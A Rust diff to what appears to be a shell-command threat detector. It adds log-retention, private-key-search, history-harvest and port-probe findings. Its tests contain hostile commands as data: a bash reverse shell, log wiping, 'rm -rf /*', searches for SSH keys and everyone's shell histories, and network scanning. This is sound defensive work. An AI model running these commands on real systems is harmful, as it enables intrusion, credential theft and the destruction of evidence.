@@ -278,8 +278,33 @@ fn anti_forensics(segments: &[Segment], out: &mut Vec<Hit>) {
                     .take_while(|w| !w.starts_with('-') && *w != "(" && *w != "!")
                     .map(|w| path_of(w))
                     .collect();
+                // `-mtime +2`, `-mmin +360`: only what is at least an hour old is deleted.
+                let aged = segment.args().windows(2).any(|w| {
+                    let minutes = match w[0].as_str() {
+                        "-mtime" | "-ctime" | "-atime" => 1440,
+                        "-mmin" | "-cmin" | "-amin" => 1,
+                        _ => return false,
+                    };
+                    w[1].strip_prefix('+').and_then(|n| n.parse::<u64>().ok()).is_some_and(|n| n * minutes >= 60)
+                });
                 if deletes {
-                    if let Some(root) = roots.iter().find(|r| is_log_path(r)) {
+                    if let Some(root) = roots.iter().find(|r| is_log_path(r)).filter(|_| aged) {
+                        out.push(hit(
+                            "command-log-retention",
+                            ANTI_FORENSICS,
+                            Level::Low,
+                            Confidence::Low,
+                            "T1070.002",
+                            EVASION,
+                            "Command deletes old log files",
+                            format!(
+                                "`find` deletes what it finds under the log directory {root}, but only files at \
+                                 least an hour old: that is how log retention is done, and it leaves the most recent \
+                                 records in place"
+                            ),
+                            VALIDATE_LOGS,
+                        ));
+                    } else if let Some(root) = roots.iter().find(|r| is_log_path(r)) {
                         out.push(hit(
                             "command-log-destruction",
                             ANTI_FORENSICS,
@@ -313,9 +338,10 @@ fn anti_forensics(segments: &[Segment], out: &mut Vec<Hit>) {
                     name != "rm" || has_flag(segment, 'r', "--recursive") || has_flag(segment, 'R', "--recursive");
                 let no_preserve = segment.args().iter().any(|w| w == "--no-preserve-root");
                 let wild_root = |p: &str| {
+                    // `rm -rf *` is whatever directory the shell was in, not the root.
                     let dir = p.trim_end_matches(['*', '/']);
                     let dir = if dir.is_empty() { "/" } else { dir };
-                    (p.ends_with('*') || recursive) && SYSTEM_ROOTS.contains(&dir)
+                    p.starts_with('/') && (p.ends_with('*') || recursive) && SYSTEM_ROOTS.contains(&dir)
                 };
                 if let Some(path) = paths.iter().find(|p| is_history_path(p)) {
                     out.push(hit(
@@ -973,7 +999,7 @@ fn directory_and_lateral(segments: &[Segment], flat: &str, out: &mut Vec<Hit>) {
                 "nmap" | "masscan" | "zmap" | "rustscan" | "naabu" => (
                     "command-network-scan",
                     DISCOVERY,
-                    Level::Medium,
+                    Level::High,
                     "T1046",
                     DISC,
                     "Command scans the network for services",
@@ -1064,6 +1090,69 @@ fn java_from_temp(segments: &[Segment], out: &mut Vec<Hit>) {
     }
 }
 
+/// Looking for other people's keys and histories: what is done after getting in, to find the
+/// way to the next host.
+fn secret_hunting(segments: &[Segment], out: &mut Vec<Hit>) {
+    const KEY_NAMES: [&str; 12] = [
+        "id_rsa",
+        "id_dsa",
+        "id_ecdsa",
+        "id_ed25519",
+        "id_*",
+        "*.pem",
+        "*.key",
+        "*.ppk",
+        "*.kdbx",
+        "*.keytab",
+        "authorized_keys",
+        "credentials",
+    ];
+    // The names `find` tests for may stand in a group, `\( -name a -o -name b \)`, which is
+    // read as segments of its own: they are looked for in the whole line.
+    if segments.iter().any(|s| s.name() == "find") {
+        let words: Vec<&str> = segments.iter().flat_map(|s| s.words.iter().map(String::as_str)).collect();
+        let wanted: Vec<&str> = words
+            .windows(2)
+            .filter(|w| ["-name", "-iname", "-path", "-wholename"].contains(&w[0]))
+            .map(|w| w[1])
+            .filter(|pattern| KEY_NAMES.contains(&file_name(pattern)))
+            .collect();
+        if !wanted.is_empty() {
+            out.push(hit(
+                "command-key-search",
+                CREDENTIAL_ACCESS,
+                Level::High,
+                Confidence::Medium,
+                "T1552.004",
+                CRED,
+                "Command searches the host for keys and credentials",
+                format!("`find` looks for files named {}", wanted.join(", ")),
+                VALIDATE_KEYS,
+            ));
+        }
+    }
+    for segment in segments {
+        let name = segment.name();
+        if READERS.contains(&name.as_str()) {
+            let histories: Vec<String> = operands(segment).map(path_of).filter(|p| is_history_path(p)).collect();
+            // One's own history is read all the time; several at once, or everyone's, is a harvest.
+            if histories.len() > 1 || histories.iter().any(|p| p.contains('*')) {
+                out.push(hit(
+                    "command-history-harvest",
+                    CREDENTIAL_ACCESS,
+                    Level::High,
+                    Confidence::Medium,
+                    "T1552.003",
+                    CRED,
+                    "Command reads the shell histories of several accounts",
+                    format!("`{name}` is given {}", histories.join(", ")),
+                    VALIDATE_KEYS,
+                ));
+            }
+        }
+    }
+}
+
 /// Everything the command line does that is worth a finding, the most severe first. One
 /// finding per id: a line that deletes two logs is one log destruction.
 pub fn classify(command: &str) -> Vec<Hit> {
@@ -1078,6 +1167,22 @@ pub fn classify(command: &str) -> Vec<Hit> {
     privilege(&segments, &mut out);
     directory_and_lateral(&segments, &flat, &mut out);
     java_from_temp(&segments, &mut out);
+    secret_hunting(&segments, &mut out);
+    if crate::hunt_checks::port_probe(&flat) {
+        out.push(hit(
+            "command-port-probe",
+            DISCOVERY,
+            Level::Medium,
+            Confidence::Medium,
+            "T1046",
+            DISC,
+            "Command tests whether a port on another host answers",
+            "something is written to /dev/tcp or /dev/udp and nothing is read back: a test of whether the port \
+             is open, done with the shell alone"
+                .into(),
+            "Find what was probed and what answered; look for connections to those hosts afterwards",
+        ));
+    }
     // The persistence hunter's reasons, as findings of their own.
     if let Some(why) = suspicious_command(command) {
         let (id, category, level, technique, tactic, title, validate): (&str, &str, Level, &str, &str, &str, &str) =
@@ -1281,10 +1386,45 @@ mod tests {
         assert_eq!(ids("psexec.py corp/admin@10.0.0.5"), ["command-remote-execution-tool"]);
         assert_eq!(ids("hashcat -m 13100 tgs.txt rockyou.txt"), ["command-kerberos-ticket-cracking"]);
         assert_eq!(ids("nmap -sV 10.0.0.0/24"), ["command-network-scan"]);
+        assert_eq!(level("nmap -sV 10.0.0.0/24"), Some(Level::High));
         assert_eq!(
             ids("mount -t cifs //10.0.0.1/SYSVOL /mnt/sysvol"),
             ["command-sysvol-password-search", "command-smb-access"]
         );
+    }
+
+    #[test]
+    fn housekeeping_and_port_tests_are_not_called_attacks() {
+        // Retention: only old files go.
+        let retention = "find /var/log/app/archive -type f -mmin +2880 -exec rm -f {} +";
+        assert_eq!(ids(retention), ["command-log-retention"]);
+        assert_eq!(level(retention), Some(Level::Low));
+        assert_eq!(ids("find /var/log/app -name '*.log' -mtime +2 -type f -delete"), ["command-log-retention"]);
+        assert_eq!(level("find /var/log -type f -delete"), Some(Level::Critical));
+        assert_eq!(level("find /var/log -mmin +5 -delete"), Some(Level::Critical), "minutes old is not retention");
+        // The directory the shell is in is not the root.
+        assert_eq!(ids("rm -rf *"), Vec::<&str>::new());
+        assert_eq!(ids("rm -rf /*"), ["command-system-destruction"]);
+        // A port test writes and reads nothing back.
+        let probe = "timeout 5 bash -c \"echo > /dev/tcp/192.0.2.8/25\" && echo REACHABLE || echo BLOCKED";
+        assert_eq!(ids(probe), ["command-port-probe"]);
+        assert_eq!(
+            ids("for x in 192.0.2.8:443; do timeout 3 bash -c \"echo >/dev/tcp/$h/$p\" 2>/dev/null && echo OK; done"),
+            ["command-port-probe"]
+        );
+        assert_eq!(ids("bash -i >& /dev/tcp/198.51.100.7/4444 0>&1"), ["command-reverse-shell"]);
+        assert_eq!(ids("exec 5<>/dev/tcp/198.51.100.7/80"), ["command-reverse-shell"]);
+    }
+
+    #[test]
+    fn looking_for_keys_and_histories() {
+        assert_eq!(
+            ids("find /root /home /opt -maxdepth 4 ( -name id_* -o -name *.pem -o -name authorized_keys )"),
+            ["command-key-search"]
+        );
+        assert_eq!(ids("find /etc -name '*.conf'"), Vec::<&str>::new());
+        assert_eq!(ids("cat /root/.bash_history /home/*/.bash_history"), ["command-history-harvest"]);
+        assert_eq!(ids("cat ~/.bash_history"), Vec::<&str>::new());
     }
 
     #[test]
